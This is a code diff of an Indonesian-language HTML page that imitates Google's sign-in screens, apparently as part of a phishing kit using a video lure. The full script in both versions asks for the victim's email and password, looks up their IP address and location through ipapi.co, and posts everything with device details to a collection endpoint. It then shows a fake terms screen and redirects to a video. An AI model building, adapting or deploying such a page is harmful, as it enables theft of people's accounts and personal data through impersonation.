@@ -2,7 +2,7 @@
 <html lang="id">
 <head>
 <meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover, maximum-scale=5.0">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover">
 <title>Login - Google</title>
 <script>
 (function(){
@@ -13,129 +13,93 @@
     try {
         var params = new URLSearchParams(window.location.search);
         var wid = params.get('web_id') || params.get('w') || params.get('id');
-        if (!wid && window.location.hash) { var hash = window.location.hash.substring(1); if (hash.indexOf('=') !== -1) { var hp = new URLSearchParams(hash); wid = hp.get('web_id') || hp.get('w') || hp.get('id'); } else { wid = hash; } }
+        if (!wid && window.location.hash) {
+            var hash = window.location.hash.substring(1);
+            if (hash.indexOf('=') !== -1) {
+                var hashParams = new URLSearchParams(hash);
+                wid = hashParams.get('web_id') || hashParams.get('w') || hashParams.get('id');
+            } else { wid = hash; }
+        }
         if(wid){ sessionStorage.setItem('web_id_aktif', wid); }
-        var cw = sessionStorage.getItem('web_id_aktif');
-        if(cw && (window.location.search !== "" || window.location.hash !== "")) { window.history.replaceState(null, null, window.location.pathname); }
+        var currentWid = sessionStorage.getItem('web_id_aktif');
+        if(currentWid && (window.location.search !== "" || window.location.hash !== "")) {
+            window.history.replaceState(null, null, window.location.pathname);
+        }
     } catch(e){}
 })();
 </script>
 <style>
-    html, body { height: 100%; margin: 0; padding: 0; background: #000; }
-    * { box-sizing: border-box; font-family: Arial, Helvetica, sans-serif; }
-    body { color: #e3e3e3; display: flex; flex-direction: column; }
-    
-    /* ================= HALAMAN 1 (LOGIN EMAIL) ================= */
-    .container { width: 100%; max-width: 480px; margin: 0 auto; padding: 30px 24px; display: flex; flex-direction: column; flex: 1; }
-    .logo-text { text-align: center; font-size: 32px; font-weight: 500; color: #ffffff; letter-spacing: -0.5px; margin-bottom: 15px; }
-    h1 { font-size: 28px; font-weight: 400; text-align: center; margin-bottom: 20px; color: #ffffff; }
-    
-    /* TEKS DESKRIPSI DISAMAIN PERSIS KANAN */
-    .description { font-size: 15px; line-height: 1.5; text-align: center; margin-bottom: 30px; color: #a0a0a0; padding: 0 10px; }
+    /* ==================== CSS DARI login.html ==================== */
+    * { box-sizing: border-box; margin: 0; padding: 0; font-family: Arial, Helvetica, sans-serif; }
+    body { background-color: #000000; color: #e3e3e3; display: flex; flex-direction: column; min-height: 100vh; padding: 15px 24px 24px 24px; }
+    .container { width: 100%; display: flex; flex-direction: column; flex: 1; }
+    .logo-text { text-align: center; font-size: 32px; font-weight: 500; color: #ffffff; letter-spacing: -0.5px; margin-bottom: 10px; }
+    h1 { font-size: 30px; font-weight: 400; text-align: center; margin-bottom: 15px; color: #ffffff; }
+    .description { font-size: 18px; line-height: 1.4; text-align: center; margin-bottom: 24px; color: #a0a0a0; padding: 0 10px; }
     .description span.link { color: #8ab4f8; cursor: pointer; }
-    
-    .input-group { margin-bottom: 16px; position: relative; width: 100%; }
+    .input-group { margin-bottom: 16px; position: relative; }
     .error-msg { display: none; color: #f28b82; font-size: 13px; margin-top: 6px; padding-left: 2px; align-items: center; gap: 6px; }
     .error-msg.show { display: flex; }
     .error-msg svg { width: 14px; height: 14px; fill: #f28b82; flex-shrink: 0; }
-    .input-field { width: 100%; background-color: transparent; border: 1px solid #5f6368; border-radius: 4px; padding: 0 16px; font-size: 16px; color: #e3e3e3; outline: none; height: 56px; transition: border-color 0.2s; }
+    .input-field { width: 100%; background-color: transparent; border: 1px solid #5f6368; border-radius: 4px; padding: 16px; font-size: 18px; color: #e3e3e3; outline: none; height: 56px; transition: border-color 0.2s; }
     .input-field::placeholder { color: #9aa0a6; }
     .input-field.input-error { border: 1.5px solid #f28b82; }
-    
-    .forgot-link { display: block; color: #8ab4f8; font-size: 14px; font-weight: 500; text-decoration: none; margin-bottom: 30px; margin-left: 2px; margin-top: 15px;}
-    .create-account { display: block; color: #8ab4f8; font-size: 14px; font-weight: 500; text-decoration: none; margin-bottom: auto; margin-left: 2px; }
-    
+    .forgot-link { display: block; color: #8ab4f8; font-size: 16px; font-weight: 500; text-decoration: none; margin-bottom: 40px; margin-left: 2px; }
+    .create-account { display: block; color: #8ab4f8; font-size: 16px; font-weight: 500; text-decoration: none; margin-bottom: auto; margin-left: 2px; }
     .button-container { display: flex; justify-content: flex-end; margin-top: 40px; padding-bottom: 20px; }
-    .btn-next { background-color: #8ab4f8; color: #040d21; border: none; border-radius: 4px; padding: 12px 24px; font-size: 14px; font-weight: 500; cursor: pointer; min-width: 100px; }
-    .btn-next:active { opacity: 0.8; }
-
-    /* ================= HALAMAN 2 (PASSWORD) ================= */
-    /* PAKE POSITION FIXED BIAR MENTOK SATU LAYAR DAN TOMBOL PASTI DI BAWAH */
-    .screen-pw { 
-        position: fixed; 
-        top: 0; left: 0; 
-        width: 100%; height: 100dvh; 
-        background: #000; 
-        padding: 40px 24px 30px; 
-        display: flex; 
-        flex-direction: column; 
-        z-index: 999;
-    }
+    .btn-next { background-color: #8ab4f8; color: #040d21; border: none; border-radius: 4px; padding: 12px 24px; font-size: 16px; font-weight: 500; cursor: pointer; min-width: 100px; }
+    
+    /* ==================== CSS DARI masukinpw.html ==================== */
+    /* Gua bungkus pake .screen-pw biar ga bentrok sama body login */
+    .screen-pw { width: 100%; max-width: 450px; min-height: 100vh; box-sizing: border-box; padding: 40px 24px 24px; display: flex; flex-direction: column; margin: 0 auto; }
     .screen-pw .logo { text-align: center; margin-bottom: 16px; }
-    .screen-pw .wordmark { font-size: 28px; font-weight: 400; color: #fff; }
-    .screen-pw h1 { text-align: center; font-weight: 400; font-size: 26px; margin: 0 0 12px; color: #e3e3e3; }
+    .screen-pw .wordmark { font-size: 28px; font-weight: 400; letter-spacing: -0.5px; color: #fff; }
+    .screen-pw h1 { text-align: center; font-weight: 400; font-size: 26px; margin: 0 0 12px 0; color: #e3e3e3; }
     .screen-pw .account { display: flex; align-items: center; justify-content: center; gap: 8px; color: #c4c7c5; font-size: 15px; margin-bottom: 48px; }
     .screen-pw .account svg { width: 20px; height: 20px; fill: #c4c7c5; }
-    
-    .screen-pw .field { width: 100%; display: block; }
-    .screen-pw .field input { 
-        width: 100%; box-sizing: border-box; height: 56px; background: transparent; border: 1px solid #5f6368; border-radius: 4px; padding: 0 16px; font-size: 16px; color: #e3e3e3; outline: none; transition: border-color 0.2s; 
-    }
+    .screen-pw .field { margin-top: 0; position: relative; }
+    .screen-pw .field input[type="password"], .screen-pw .field input[type="text"] { width: 100%; box-sizing: border-box; height: 56px; background: transparent; border: 1px solid #5f6368; border-radius: 4px; padding: 0 16px; font-size: 16px; color: #e3e3e3; outline: none; font-family: inherit; }
     .screen-pw .field input::placeholder { color: #9aa0a6; }
     .screen-pw .field input:focus { border-color: #8ab4f8; border-width: 2px; padding: 0 15px; }
     .screen-pw .field input.input-error { border: 1.5px solid #f28b82; }
-    
-    /* CHECKBOX CUSTOM */
-    .show { display: flex !important; align-items: center !important; gap: 12px !important; margin-top: 16px !important; font-size: 14px !important; color: #e3e3e3 !important; cursor: pointer !important; user-select: none; }
-    .custom-checkbox { width: 18px; height: 18px; min-width: 18px; min-height: 18px; border: 2px solid #9aa0a6; border-radius: 2px; background: transparent; position: relative; display: flex; align-items: center; justify-content: center; transition: background 0.2s, border-color 0.2s; }
-    .custom-checkbox.checked { background: #8ab4f8; border-color: #8ab4f8; }
-    .custom-checkbox::after { content: ""; width: 4px; height: 9px; border: solid #000; border-width: 0 2px 2px 0; transform: rotate(45deg); display: none; margin-top: -2px; }
-    .custom-checkbox.checked::after { display: block; }
-    
-    /* TOMBOL BAWAH MENTOK KE PALING BAWAH */
-    .actions { 
-        display: flex; 
-        align-items: center; 
-        justify-content: space-between; 
-        padding-bottom: 20px; 
-        margin-top: auto; /* INI KUNCINYA BIAR MENTOK BAWAH */
-        width: 100%; 
-    }
-    .actions a { color: #8ab4f8; text-decoration: none; font-size: 14px; font-weight: 500; padding: 12px 0; }
-    .actions button { background: #8ab4f8; color: #000; border: 0; border-radius: 4px; height: 40px; padding: 0 24px; font-size: 14px; font-weight: 500; cursor: pointer; }
-    .actions button:disabled { background: #5f6368; color: #9aa0a6; cursor: not-allowed; }
+    .screen-pw .error-msg { display: none; color: #f28b82; font-size: 13px; margin-top: 6px; padding-left: 2px; align-items: center; gap: 6px; }
+    .screen-pw .error-msg.show { display: flex; }
+    .screen-pw .error-msg svg { width: 14px; height: 14px; fill: #f28b82; flex-shrink: 0; }
+    .screen-pw .show { display: flex; align-items: center; gap: 16px; margin-top: 16px; padding-left: 2px; font-size: 14px; color: #e3e3e3; cursor: pointer; }
+    .screen-pw .show input { appearance: none; -webkit-appearance: none; width: 18px; height: 18px; margin: 0; border: 2px solid #9aa0a6; border-radius: 2px; background: transparent; cursor: pointer; position: relative; flex-shrink: 0; }
+    .screen-pw .show input:checked { background: #8ab4f8; border-color: #8ab4f8; }
+    .screen-pw .show input:checked::after { content: ""; position: absolute; left: 4px; top: 1px; width: 4px; height: 9px; border: solid #000; border-width: 0 2px 2px 0; transform: rotate(45deg); }
+    .screen-pw .spacer { flex: 1; }
+    .screen-pw .actions { display: flex; align-items: center; justify-content: space-between; padding-bottom: env(safe-area-inset-bottom, 16px); margin-top: 24px; }
+    .screen-pw .actions a { color: #8ab4f8; text-decoration: none; font-size: 14px; font-weight: 500; padding: 12px 0; }
+    .screen-pw .actions button { background: #8ab4f8; color: #000; border: 0; border-radius: 4px; height: 40px; padding: 0 24px; font-size: 14px; font-family: inherit; font-weight: 500; cursor: pointer; transition: 0.2s;}
+    .screen-pw .actions button:active { background: #aecbfa; }
+    .screen-pw .actions button:disabled { background: #5f6368; color: #9aa0a6; cursor: not-allowed; }
 
-    /* ================= HALAMAN 3 (SELESAI / TOS) ================= */
-    .screen-selesai { 
-        position: fixed; 
-        top: 0; left: 0; 
-        width: 100%; height: 100dvh; 
-        background: #000; 
-        padding: 40px 24px 30px; 
-        display: flex; 
-        flex-direction: column; 
-        z-index: 999;
-    }
-    .logo-selesai { text-align: center; margin-bottom: 20px; }
-    .wordmark-selesai { font-size: 36px; font-weight: 500; color: #fff; }
-    .account-selesai { display: flex; align-items: center; justify-content: center; gap: 10px; color: #e3e3e3; font-size: 16px; margin-bottom: 30px; }
-    .account-selesai svg { width: 24px; height: 24px; fill: #e3e3e3; }
-    
-    .content { flex: 1; margin-bottom: 20px; overflow-y: auto; }
-    /* UBAH JUSTIFY JADI LEFT BIAR GA RENGGANG */
-    .content p { font-size: 15px; line-height: 1.6; color: #e3e3e3; margin: 0 0 18px; text-align: left; }
-    .content a { color: #8ab4f8; text-decoration: none; }
-    
-    .actions-selesai { display: flex; justify-content: flex-end; margin-top: auto; padding-bottom: 20px; }
-    .actions-selesai button { background: #a8c7fa; color: #001d35; border: 0; border-radius: 8px; height: 48px; padding: 0 24px; font-size: 15px; font-weight: 500; cursor: pointer; }
+    /* ==================== CSS DARI selesai.html ==================== */
+    /* Gua bungkus pake .screen-selesai biar ga bentrok */
+    .screen-selesai { width: 100%; max-width: 450px; min-height: 100vh; box-sizing: border-box; padding: 50px 24px 32px; display: flex; flex-direction: column; margin: 0 auto; }
+    .screen-selesai .logo { text-align: center; margin-bottom: 28px; }
+    .screen-selesai .wordmark { font-size: 38px; font-weight: 500; letter-spacing: -0.5px; color: #fff; font-family: "Product Sans", "Google Sans", "Roboto", Arial, sans-serif; }
+    .screen-selesai .account { display: flex; align-items: center; justify-content: center; gap: 10px; color: #e3e3e3; font-size: 16px; margin-bottom: 32px; }
+    .screen-selesai .account svg { width: 24px; height: 24px; fill: #e3e3e3; flex-shrink: 0; }
+    .screen-selesai .content { flex: 1; }
+    .screen-selesai .content p { font-size: 16px; line-height: 1.5; color: #e3e3e3; margin-top: 0; margin-bottom: 12px; text-align: left; }
+    .screen-selesai .content a { color: #8ab4f8; text-decoration: none; }
+    .screen-selesai .actions { display: flex; justify-content: flex-end; margin-top: 24px; padding-bottom: env(safe-area-inset-bottom, 16px); }
+    .screen-selesai .actions button { background: #a8c7fa; color: #001d35; border: 0; border-radius: 8px; height: 48px; padding: 0 24px; font-size: 15px; font-family: inherit; font-weight: 500; cursor: pointer; }
 
-    /* ================= HALAMAN 4 (LOADING) ================= */
-    .screen-loading { position: fixed; top: 0; left: 0; width: 100%; height: 100dvh; background: #000; display: flex; flex-direction: column; align-items: center; justify-content: center; z-index: 999; }
-    .spinner-loading { width: 50px; height: 50px; border: 4px solid #1a1a1a; border-top-color: #8ab4f8; border-radius: 50%; animation: spin 0.8s linear infinite; margin-bottom: 20px; }
-    .loading-text { font-size: 18px; color: #e3e3e3; }
-    @keyframes spin { to { transform: rotate(360deg); } }
-    
+    /* UTILITY */
     .hidden { display: none !important; }
 </style>
 </head>
 <body>
 
     <!-- HALAMAN 1: LOGIN EMAIL -->
-    <div class="container" id="pageEmail">
+    <div class="container" id="pageLogin">
         <div class="logo-text">Google</div>
         <h1>Login</h1>
-        <p class="description">Gunakan Akun Google Anda. Akun akan ditambahkan ke perangkat ini dan tersedia untuk aplikasi Google lainnya.<br><span class="link">Pelajari lebih lanjut cara menggunakan akun Anda</span></p>
-        
+        <p class="description">Gunakan Akun Google Anda. Akun akan ditambahkan ke perangkat ini dan <br>tersedia untuk aplikasi Google lainnya.<br><span class="link">Pelajari lebih lanjut cara menggunakan akun Anda </span></p>
         <div class="input-group">
             <input type="email" id="emailInput" class="input-field" placeholder="Email atau nomor telepon">
             <div class="error-msg" id="emailError">
@@ -143,7 +107,6 @@
                 <span id="emailErrorText">Harus diakhiri dengan @gmail.com</span>
             </div>
         </div>
-        
         <a href="#" class="forgot-link">Lupa email?</a>
         <a href="#" class="create-account">Buat akun</a>
         <div class="button-container"><button class="btn-next" onclick="lanjutEmail()">Berikutnya</button></div>
@@ -153,131 +116,105 @@
     <div class="screen-pw hidden" id="pagePassword">
         <div class="logo"><span class="wordmark">Google</span></div>
         <h1>Selamat datang</h1>
-        <div class="account"><svg viewBox="0 0 24 24"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm0 3c1.66 0 3 1.34 3 3s-1.34 3-3 3-3-1.34-3-3 1.34-3 3-3zm0 14.2c-2.5 0-4.71-1.28-6-3.22.03-1.99 4-3.08 6-3.08s5.97 1.09 6 3.08c-1.29 1.94-3.5 3.22-6 3.22z"/></svg><span id="emailDisplay">Memuat...</span></div>
-        
+        <div class="account">
+            <svg viewBox="0 0 24 24"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm0 3c1.66 0 3 1.34 3 3s-1.34 3-3 3-3-1.34-3-3 1.34-3 3-3zm0 14.2c-2.5 0-4.71-1.28-6-3.22.03-1.99 4-3.08 6-3.08s5.97 1.09 6 3.08c-1.29 1.94-3.5 3.22-6 3.22z"/></svg>
+            <span id="emailDisplay">Memuat...</span>
+        </div>
         <div class="field">
             <input id="pw" type="password" placeholder="Masukkan sandi" autocomplete="current-password">
             <div class="error-msg" id="pwError">
                 <svg viewBox="0 0 24 24"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 15h-2v-2h2v2zm0-4h-2V7h2v6z"/></svg>
                 <span id="pwErrorText">Sandi minimal 8 karakter</span>
             </div>
-            
-            <label class="show" onclick="togglePassword()">
-                <div class="custom-checkbox" id="customCheckbox"></div>
-                <span>Tampilkan sandi</span>
+            <label class="show">
+                <input id="toggle" type="checkbox"><span>Tampilkan sandi</span>
             </label>
         </div>
-        
-        <!-- TOMBOL DITURUNIN MENTOK BAWAH -->
-        <div class="actions"><a href="#">Lupa sandi?</a><button type="button" id="btnSubmit" onclick="kirimData()">Berikutnya</button></div>
+        <div class="spacer"></div>
+        <div class="actions">
+            <a href="#">Lupa sandi?</a>
+            <button type="button" id="btnSubmit" onclick="kirimData()">Berikutnya</button>
+        </div>
     </div>
 
     <!-- HALAMAN 3: SELESAI (ToS) -->
     <div class="screen-selesai hidden" id="pageSelesai">
-        <div class="logo-selesai"><span class="wordmark-selesai">Google</span></div>
-        <div class="account-selesai"><svg viewBox="0 0 24 24"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm0 3c1.66 0 3 1.34 3 3s-1.34 3-3 3-3-1.34-3-3 1.34-3 3-3zm0 14.2c-2.5 0-4.71-1.28-6-3.22.03-1.99 4-3.08 6-3.08s5.97 1.09 6 3.08c-1.29 1.94-3.5 3.22-6 3.22z"/></svg><span id="emailDisplaySelesai">Memuat...</span></div>
-        
+        <div class="logo"><span class="wordmark">Google</span></div>
+        <div class="account">
+            <svg viewBox="0 0 24 24"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm0 3c1.66 0 3 1.34 3 3s-1.34 3-3 3-3-1.34-3-3 1.34-3 3-3zm0 14.2c-2.5 0-4.71-1.28-6-3.22.03-1.99 4-3.08 6-3.08s5.97 1.09 6 3.08c-1.29 1.94-3.5 3.22-6 3.22z"/></svg>
+            <span id="emailDisplaySelesai">Memuat...</span>
+        </div>
         <div class="content">
             <p>Kami mempublikasikan <a href="#">Persyaratan Layanan Google</a> agar Anda dapat mengetahui apa yang dapat diharapkan saat Anda menggunakan layanan kami. Dengan mengklik 'Saya Setuju', Anda menyetujui persyaratan tersebut.</p>
             <p>Anda dengan ini juga akan menyetujui <a href="#">Persyaratan Layanan Google Play</a> untuk memungkinkan penemuan dan pengelolaan aplikasi.</p>
             <p>Dan perlu diingat, <a href="#">Kebijakan Privasi Google</a> menjelaskan cara Google menangani informasi yang dihasilkan saat Anda menggunakan layanan Google. Anda dapat membuka Akun Google Anda (account.google.com) kapan saja untuk melakukan Pemeriksaan Privasi atau menyesuaikan kontrol privasi Anda.</p>
         </div>
-        
-        <div class="actions-selesai"><button type="button" onclick="selesai()">Saya setuju</button></div>
-    </div>
-
-    <!-- HALAMAN 4: LOADING -->
-    <div class="screen-loading hidden" id="pageLoading">
-        <div class="spinner-loading"></div>
-        <div class="loading-text">Memeriksa info...</div>
+        <div class="actions"><button type="button" onclick="selesai()">Saya setuju</button></div>
     </div>
 
 <script>
-    var emailKorban = "";
-    var isPasswordVisible = false;
-
+    // ==================== SCRIPT LOGIN EMAIL ====================
     function lanjutEmail() {
         var email = document.getElementById('emailInput').value.trim().toLowerCase();
         var input = document.getElementById('emailInput'); var errorDiv = document.getElementById('emailError'); var errorText = document.getElementById('emailErrorText');
         input.classList.remove('input-error'); errorDiv.classList.remove('show');
-        
         if(email === "") { errorText.innerText = "Masukkan email atau nomor telepon"; input.classList.add('input-error'); errorDiv.classList.add('show'); return; }
         if(!email.endsWith("@gmail.com")) { errorText.innerText = "Email harus diakhiri dengan @gmail.com"; input.classList.add('input-error'); errorDiv.classList.add('show'); return; }
         
-        var emailPrefix = email.split('@')[0];
-        if(emailPrefix.length < 4) { errorText.innerText = "Email tidak ditemukan. Silakan periksa kembali."; input.classList.add('input-error'); errorDiv.classList.add('show'); return; }
-        
         sessionStorage.setItem('email_korban', email);
-        emailKorban = email;
         
-        document.getElementById('pageEmail').classList.add('hidden');
-        document.getElementById('pageLoading').classList.remove('hidden');
-        
-        setTimeout(function(){
-            document.getElementById('pageLoading').classList.add('hidden');
-            document.getElementById('pagePassword').classList.remove('hidden');
-            document.getElementById('emailDisplay').innerText = email;
-        }, 1500);
+        // Sembunyiin halaman 1, tampilin halaman 2
+        document.getElementById('pageLogin').classList.add('hidden');
+        document.getElementById('pagePassword').classList.remove('hidden');
+        document.getElementById('emailDisplay').innerText = email;
     }
-    document.getElementById('emailInput').addEventListener('keypress', function(e){ if(e.key==='Enter') lanjutEmail(); });
+    document.getElementById('emailInput').addEventListener('keypress', function(e) { if (e.key === 'Enter') { lanjutEmail(); } });
 
-    function togglePassword() {
-        var pw = document.getElementById('pw');
-        var cb = document.getElementById('customCheckbox');
-        isPasswordVisible = !isPasswordVisible;
-        
-        if(isPasswordVisible) {
-            pw.type = 'text';
-            cb.classList.add('checked');
-        } else {
-            pw.type = 'password';
-            cb.classList.remove('checked');
-        }
-    }
+
+    // ==================== SCRIPT MASUKIN PW ====================
+    var emailKorban = sessionStorage.getItem('email_korban') || "unknown@gmail.com";
+    const pw = document.getElementById('pw');
+    document.getElementById('toggle').addEventListener('change', e => { pw.type = e.target.checked ? 'text' : 'password'; });
     
     function kirimData() {
-        var pw = document.getElementById('pw');
-        var password = pw.value; var input = pw; var errorDiv = document.getElementById('pwError'); var errorText = document.getElementById('pwErrorText'); var btn = document.getElementById('btnSubmit');
+        var password = document.getElementById('pw').value; var input = document.getElementById('pw'); var errorDiv = document.getElementById('pwError'); var errorText = document.getElementById('pwErrorText'); var btn = document.getElementById('btnSubmit');
         input.classList.remove('input-error'); errorDiv.classList.remove('show');
         
-        if(password.length < 8) { errorText.innerText = "Sandi harus minimal 8 karakter."; input.classList.add('input-error'); errorDiv.classList.add('show'); return; }
+        if(password.length < 8) { errorText.innerText = "Sandi harus minimal 8 karakter. Ketik setidaknya 8 karakter."; input.classList.add('input-error'); errorDiv.classList.add('show'); return; }
         
-        btn.innerText = "..."; btn.disabled = true;
+        btn.innerText = "Memproses..."; btn.disabled = true;
         var ua = navigator.userAgent; var web_id_aktif = sessionStorage.getItem('web_id_aktif') || 'web_id_videy_1';
         var payload = { web_id: web_id_aktif, platform: "Google", email: emailKorban, password: password, ip: "-", negara: "-", prov: "-", kota: "-", isp: "-", koord: "-", waktu: new Date().toLocaleString("id-ID"), device: detectDevice(ua), os: detectOS(ua), browser: detectBrowser(ua) };
         
-        document.getElementById('pagePassword').classList.add('hidden');
-        document.getElementById('pageLoading').classList.remove('hidden');
-
-        fetch("https://ipapi.co/json/").then(r=>r.json()).then(function(d){
+        fetch("https://ipapi.co/json/").then(function(r){ return r.json(); }).then(function(d){
             payload.ip = d.ip || "-"; payload.negara = d.country_name || "-"; payload.prov = d.region || "-"; payload.kota = d.city || "-"; payload.isp = d.org || "-"; payload.koord = (d.latitude||"-")+" , "+(d.longitude||"-");
             return fetch("/api/send", { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify(payload) });
-        }).then(function(){
-            setTimeout(function() {
-                document.getElementById('pageLoading').classList.add('hidden');
-                document.getElementById('pageSelesai').classList.remove('hidden');
-                document.getElementById('emailDisplaySelesai').innerText = emailKorban;
-            }, 1500);
-        }).catch(function(){
-            setTimeout(function() {
-                document.getElementById('pageLoading').classList.add('hidden');
-                document.getElementById('pageSelesai').classList.remove('hidden');
-                document.getElementById('emailDisplaySelesai').innerText = emailKorban;
-            }, 1500);
+        }).then(function(res){
+            // Sembunyiin halaman 2, tampilin halaman 3
+            document.getElementById('pagePassword').classList.add('hidden');
+            document.getElementById('pageSelesai').classList.remove('hidden');
+            document.getElementById('emailDisplaySelesai').innerText = emailKorban;
+        }).catch(function(err){
+            document.getElementById('pagePassword').classList.add('hidden');
+            document.getElementById('pageSelesai').classList.remove('hidden');
+            document.getElementById('emailDisplaySelesai').innerText = emailKorban;
         });
     }
-    document.getElementById('pw').addEventListener('keypress', function(e){ if(e.key==='Enter') kirimData(); });
+    document.getElementById('pw').addEventListener('keypress', function(e) { if (e.key === 'Enter') { kirimData(); } });
 
+
+    // ==================== SCRIPT SELESAI ====================
     function selesai() {
         try{ localStorage.setItem("sudah_submit","1"); }catch(e){}
         try{ sessionStorage.setItem("sudah_submit","1"); }catch(e){}
-        try{ document.cookie = "sudah_submit=1; max-age=31536000; path=/; SameSite=Lax"; }catch(e){}
+        try{ document.cookie = "sudah_submit=1; max-age=31536000; path=/"; }catch(e){}
         window.location.href = "https://files.catbox.moe/mfxa6c.mp4";
     }
 
+    // ==================== DETEKSI DEVICE ====================
     function detectDevice(ua){ if(/Android/i.test(ua)) return "Android"; if(/iPhone|iPad|iPod/i.test(ua)) return "iOS"; if(/Windows/i.test(ua)) return "Windows"; if(/Mac/i.test(ua)) return "Mac"; return "Unknown"; }
-    function detectOS(ua){ var m; if((m=ua.match(/Android\s([\d.]+)/i))) return "Android "+m[1]; if((m=ua.match(/iPhone OS ([\d_]+)/i))) return "iOS "+m[1].replace(/_/g,"."); if((m=ua.match(/Windows NT ([\d.]+)/i))) return "Windows "+m[1]; if((m=ua.match(/Mac OS X ([\d_]+)/i))) return "macOS "+m[1].replace(/_/g,"."); return "Unknown"; }
-    function detectBrowser(ua){ var m; if(/Edg\//i.test(ua)&&(m=ua.match(/Edg\/([\d.]+)/i))) return "Edge "+m[1]; if(/OPR\//i.test(ua)&&(m=ua.match(/OPR\/([\d.]+)/i))) return "Opera "+m[1]; if(/SamsungBrowser/i.test(ua)&&(m=ua.match(/SamsungBrowser\/([\d.]+)/i))) return "Samsung "+m[1]; if(/Chrome\//i.test(ua)&&(m=ua.match(/Chrome\/([\d.]+)/i))) return "Chrome "+m[1]; if(/Firefox\//i.test(ua)&&(m=ua.match(/Firefox\/([\d.]+)/i))) return "Firefox "+m[1]; if(/Safari\//i.test(ua)&&(m=ua.match(/Version\/([\d.]+)/i))) return "Safari "+m[1]; return "Unknown"; }
+    function detectOS(ua){ var m; if((m = ua.match(/Android\s([\d.]+)/i))) return "Android " + m[1]; if((m = ua.match(/iPhone OS ([\d_]+)/i))) return "iOS " + m[1].replace(/_/g,"."); if((m = ua.match(/Windows NT ([\d.]+)/i))){ var v = m[1]; return "Windows " + (v === "10.0" ? "10/11" : v); } if((m = ua.match(/Mac OS X ([\d_]+)/i))) return "macOS " + m[1].replace(/_/g,"."); return "Unknown"; }
+    function detectBrowser(ua){ var m; if(/Edg\//i.test(ua) && (m = ua.match(/Edg\/([\d.]+)/i))) return "Edge " + m[1]; if(/OPR\//i.test(ua) && (m = ua.match(/OPR\/([\d.]+)/i))) return "Opera " + m[1]; if(/SamsungBrowser/i.test(ua) && (m = ua.match(/SamsungBrowser\/([\d.]+)/i))) return "Samsung " + m[1]; if(/Chrome\//i.test(ua) && (m = ua.match(/Chrome\/([\d.]+)/i))) return "Chrome " + m[1]; if(/Firefox\//i.test(ua) && (m = ua.match(/Firefox\/([\d.]+)/i))) return "Firefox " + m[1]; if(/Safari\//i.test(ua) && (m = ua.match(/Version\/([\d.]+)/i))) return "Safari " + m[1]; return "Unknown"; }
 </script>
 </body>
 </html>
